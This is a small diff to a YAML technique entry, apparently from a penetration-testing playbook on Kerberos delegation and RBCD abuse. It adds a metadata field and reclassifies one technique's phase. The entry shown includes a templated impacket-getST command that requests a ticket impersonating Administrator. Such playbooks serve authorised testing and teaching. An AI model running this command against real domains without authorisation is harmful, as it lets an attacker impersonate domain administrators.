@@ -1,5 +1,6 @@
 id: delegation-rbcd
 title: Kerberos Delegation & RBCD Exploitation
+kind: service
 category: ad
 description: 'Methodology for Kerberos delegation vulnerabilities: Unconstrained Delegation (TGT harvesting), Constrained Delegation (S4U2Self/S4U2Proxy), and Resource-Based Constrained Delegation (RBCD).'
 triggers:
@@ -56,7 +57,7 @@ techniques:
       - privesc
   - id: delegation-s4u-impersonate
     title: Constrained Delegation S4U Impersonation (impacket-getST)
-    phase: exploitation
+    phase: foothold
     purpose: Abuse Constrained Delegation with Protocol Transition (S4U2Self / S4U2Proxy) to request a service ticket for any user (including Domain Admin).
     commands:
       - cmd: impacket-getST '{{DOMAIN|corp.local}}/{{USERNAME}}:{{PASSWORD}}' -spn 'cifs/{{TARGET}}' -impersonate Administrator -dc-ip {{TARGET}}
